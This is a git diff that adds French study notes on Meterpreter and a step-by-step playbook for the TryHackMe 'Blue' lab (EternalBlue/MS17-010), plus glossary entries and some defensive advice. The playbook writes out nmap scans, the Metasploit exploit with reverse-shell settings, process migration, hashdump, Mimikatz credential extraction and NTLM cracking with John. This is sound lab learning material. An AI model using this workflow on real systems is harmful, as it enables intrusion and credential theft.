@@ -1675,6 +1675,163 @@ exploit                                          # lancer (alias : run)
 
 ---
 
+#### Meterpreter (l'agent de post-exploitation)
+
+**Définition (entretien) :** Meterpreter est le **payload avancé** de Metasploit. Une fois l'exploit réussi, il te donne un agent qui vit **dans la mémoire** de la cible (pas de fichier sur le disque, donc discret) et t'offre un jeu de commandes riche pour piller, élever tes privilèges et rebondir.
+
+**Le prompt `meterpreter >` veut dire que tu contrôles la cible.** Ses commandes ne sont ni du Linux ni du Windows, c'est un langage à lui.
+
+**Reconnaissance : où suis-je et qui suis-je**
+
+| Commande | Ce qu'elle fait | Exemple |
+|---|---|---|
+| `sysinfo` | OS, architecture (x86/x64), nom de la machine, domaine | `sysinfo` |
+| `getuid` | Sous quel compte tourne l'agent | `getuid` |
+| `getprivs` | Les privilèges du compte courant | `getprivs` |
+| `ps` | Liste tous les processus (PID, arch, compte propriétaire) | `ps` |
+| `pwd` / `ls` | Dossier courant et son contenu, côté cible | `ls` |
+| `ipconfig` / `route` | Config réseau de la cible (utile pour le pivot) | `ipconfig` |
+
+**Manipuler les fichiers (entre ta machine et la cible)**
+
+| Commande | Sens | Exemple |
+|---|---|---|
+| `cat` | Lire un fichier de la cible | `cat "c:\\flag1.txt"` |
+| `download` | Cible → ta machine | `download "c:\\loot\\notes.txt"` |
+| `upload` | Ta machine → cible | `upload monoutil.exe "c:\\temp\\"` |
+| `search -f` | Chercher un fichier sur la cible | `search -f flag*.txt` |
+| `edit` | Éditer un fichier sur la cible | `edit fichier.txt` |
+
+> **`search -f flag*.txt` est le réflexe pour trouver un flag** sans connaître son chemin exact. Il balaie tout le disque et te donne l'emplacement.
+
+**Élévation et vol d'identifiants**
+
+| Commande | Ce qu'elle fait | Note |
+|---|---|---|
+| `getsystem` | Tente d'obtenir `NT AUTHORITY\SYSTEM` (le root de Windows) | Échoue parfois, dépend du contexte |
+| `hashdump` | Extrait les hash NTLM de tous les comptes (base SAM) | Nécessite les privilèges SYSTEM |
+| `load kiwi` puis `creds_all` | Charge Mimikatz, extrait mots de passe et tickets en mémoire | Le gros calibre |
+
+**Gérer la session**
+
+| Commande | Ce qu'elle fait |
+|---|---|
+| `shell` | Ouvre un vrai `cmd.exe` **sur la cible** (le prompt devient `C:\...>`) |
+| `background` (ou Ctrl+Z) | Renvoie l'agent en fond, retour à `msf6 >` |
+| `migrate <PID>` | Déplace l'agent dans un autre processus |
+| `exit` | Ferme la session |
+
+---
+
+#### `migrate` : pourquoi et vers quoi
+
+**Le problème :** ton agent Meterpreter vit dans le processus créé par l'exploit. Ce processus peut être **instable** ou **se fermer**, et ta session meurt avec lui. `migrate` déplace l'agent dans un processus plus sûr.
+
+**Vers quel processus migrer (la vraie règle, pas un numéro) :** choisis dans la sortie de `ps` un processus qui est à la fois :
+1. De la **même architecture** que le système (x64 sur un Windows 64 bits)
+2. Détenu par **`NT AUTHORITY\SYSTEM`** (pour garder les privilèges max)
+3. **Stable et permanent**, c'est-à-dire un service système qui ne se ferme pas
+
+Bons candidats classiques : **`spoolsv.exe`** (spouleur d'impression), `services.exe`, `lsass.exe`, `winlogon.exe`.
+
+```
+ps                      # repérer le PID du processus cible dans la liste
+migrate 532             # 532 est un EXEMPLE, ton PID sera different a chaque boot
+```
+
+> **Le piège que Gemini n'explique pas :** le PID `532` n'est **pas** une donnée à mémoriser. Il change à chaque redémarrage de la machine. Ce qui se retient, c'est "je migre vers un `spoolsv.exe` en SYSTEM x64", puis je lis son PID **dans ma propre sortie `ps`** du moment.
+
+---
+
+#### Playbook : la salle Blue (EternalBlue / MS17-010)
+
+> La méthode complète, dans l'ordre, pour répondre aux questions de la salle **sans guide**. C'est ce workflow qu'il faut avoir sous les yeux, pas les réponses.
+
+**Étape 1 — Scanner la cible**
+```
+nmap -sV -p- -T4 <IP_CIBLE> -oN blue_scan.txt
+```
+
+> **Question "combien de ports ouverts sous 1000 ?"** : lance le scan, puis **compte les lignes `open` dont le numéro de port est inférieur à 1000**. Le scan par défaut (`nmap <IP>`) couvre déjà les 1000 ports les plus courants, ce qui suffit pour cette question précise. Tu peux aussi cibler : `nmap -p1-1000 <IP>` puis compter les `open`.
+
+**Étape 2 — Identifier la vulnérabilité**
+```
+nmap -p 445 --script vuln <IP_CIBLE>
+```
+
+> **Question "à quoi la machine est-elle vulnérable ?" (format `ms??-???`)** : le script `vuln` de nmap teste les failles connues et affiche en clair `smb-vuln-ms17-010: VULNERABLE`. La réponse au format demandé est donc **ms17-010**. C'est la méthode, pas un devinage.
+
+**Étape 3 — Exploiter avec Metasploit**
+```
+msfconsole
+search ms17-010
+use exploit/windows/smb/ms17_010_eternalblue
+show options
+set RHOSTS <IP_CIBLE>
+set LHOST <TON_IP_VPN>          # ton IP tun0, PAS ton IP locale
+exploit
+```
+
+> **Le piège LHOST :** en VPN TryHackMe, `LHOST` doit être ton IP `tun0` (celle du VPN), pas `eth0`. Sinon le reverse shell ne revient jamais. Vérifie avec `ip a` et regarde l'interface `tun0`.
+
+**Étape 4 — Stabiliser la session**
+
+L'exploit ouvre parfois un simple shell, pas un Meterpreter. Si besoin, le mettre en fond (`Ctrl+Z`) et le convertir, puis :
+```
+ps                              # trouver un spoolsv.exe en SYSTEM x64
+migrate <PID_trouve>            # stabiliser l'agent
+getuid                          # confirmer NT AUTHORITY\SYSTEM
+```
+
+**Étape 5 — Piller (loot)**
+```
+hashdump                        # extraire les hash NTLM de tous les comptes
+```
+
+Le hashdump donne des lignes au format :
+```
+Utilisateur:RID:LMhash:NThash:::
+```
+- Le **premier** hash (souvent `aad3b435...`) est la partie **LM**, désactivée, à ignorer.
+- Le **second** est le **NTHash**, celui qu'on casse.
+
+**Étape 6 — Casser le mot de passe (hors ligne)**
+
+On isole le NTHash et on le passe à John au format `NT` (déjà documenté dans la section John) :
+```
+john --format=NT --wordlist=/usr/share/wordlists/rockyou.txt hash.txt
+```
+
+> Le mot de passe qui en sort, **je ne le note pas ici**. Une valeur de flag ou de mot de passe ne resservira jamais, et publier du contenu de salle active est interdit par TryHackMe. C'est la méthode qui se garde.
+
+**Étape 7 — Trouver les flags**
+
+Trois flags, cachés à des emplacements qui **enseignent où un attaquant fouille** sur Windows :
+
+| Flag | Emplacement | Ce que ça enseigne |
+|---|---|---|
+| 1 | Racine du disque `C:\` | Le premier endroit qu'on regarde après un accès |
+| 2 | `C:\Windows\System32\config\` | Là où vit la base **SAM** (les mots de passe Windows) |
+| 3 | `C:\Users\<user>\Documents\` | Les documents personnels, zone de pillage classique |
+
+Réflexe pour les localiser sans connaître le nom exact :
+```
+search -f flag*.txt
+```
+
+> **Le piège cmd vs Meterpreter (vécu dans la salle) :** dans un `shell` Windows, `cat` **n'existe pas**, c'est `type` :
+> ```
+> type C:\Users\Jon\Documents\flag3.txt
+> ```
+> `cat` marche dans Meterpreter, `type` marche dans `cmd.exe`. Confondre les deux donne `'cat' is not recognized`.
+
+**Ce que la salle Blue enseigne, au-delà des flags**
+- **EternalBlue (MS17-010)** exploite une faille du protocole **SMBv1** de Windows, volée à la NSA et publiée par les Shadow Brokers en 2017. C'est le moteur des rançongiciels **WannaCry** et **NotPetya**.
+- **Où Windows range les mots de passe :** dans la base **SAM** (`C:\Windows\System32\config\`) sur le disque, et en mémoire vive via le processus **`lsass.exe`** (la cible de Mimikatz).
+- **Défense :** désactiver SMBv1, appliquer le patch MS17-010 (mars 2017), segmenter le réseau. Une machine encore vulnérable en 2026 est une faute de gestion des correctifs.
+
+---
+
 ## 4. Glossaire (concepts & définitions)
 
 > Mes définitions, avec mes mots.
@@ -1763,6 +1920,15 @@ exploit                                          # lancer (alias : run)
 - **Encodage (base64)** : transformer des données pour le transport. Réversible par tous, aucune sécurité (à ne pas confondre avec le chiffrement).
 - **PCI DSS** : norme obligatoire pour manipuler des données de cartes bancaires (chiffrement au repos et en transit).
 - **tcpdump** : capturer et filtrer le trafic réseau en ligne de commande. Le cousin CLI de Wireshark.
+- **Meterpreter** : le payload avancé de Metasploit, un agent qui vit en mémoire de la cible et donne des commandes de post-exploitation (`sysinfo`, `ps`, `migrate`, `hashdump`, `shell`).
+- **EternalBlue (MS17-010)** : exploit d'une faille de SMBv1 (Windows), publié en 2017. Moteur de WannaCry et NotPetya. La salle Blue de TryHackMe.
+- **SMB (Server Message Block)** : protocole Windows de partage de fichiers et d'imprimantes (port 445). SMBv1 est obsolète et dangereux.
+- **Base SAM (Security Account Manager)** : le fichier où Windows stocke les hash des mots de passe locaux (`C:\Windows\System32\config\`).
+- **lsass.exe** : le processus Windows qui gère l'authentification et garde des identifiants en mémoire vive. Cible n°1 de Mimikatz.
+- **hashdump** : commande Meterpreter qui extrait les hash NTLM de la base SAM. Nécessite les privilèges SYSTEM.
+- **migrate** : commande Meterpreter qui déplace l'agent dans un autre processus, pour stabiliser la session et garder les privilèges.
+- **NTHash** : la vraie empreinte du mot de passe Windows (la 2e moitié d'une ligne hashdump). Se casse avec John au format `NT`.
+- **Loot / Looting** : la phase de pillage après compromission (documents, mots de passe, clés) dans `C:\Users\<user>\Documents`, Desktop, Downloads.
 
 ---
 
